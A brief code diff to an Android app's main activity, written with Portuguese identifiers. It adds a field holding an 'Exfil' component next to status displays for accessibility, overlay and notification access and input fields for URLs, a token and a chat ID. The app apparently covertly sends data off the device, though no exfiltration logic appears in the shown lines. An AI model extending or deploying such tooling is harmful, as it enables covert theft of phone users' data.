@@ -46,6 +46,7 @@ public class MainActivity extends Activity {
 
     private final Handler h = new Handler(Looper.getMainLooper());
     private boolean vivo = true;
+    private final Exfil exfil = Exfil.obter(this);
 
     private TextView stAcess, stNotif, stOverlay, stRede, stFila, stEnv, stMortos, stBateria, stErro, console;
     private EditText edUrl, edUrl2, edToken, edChat;
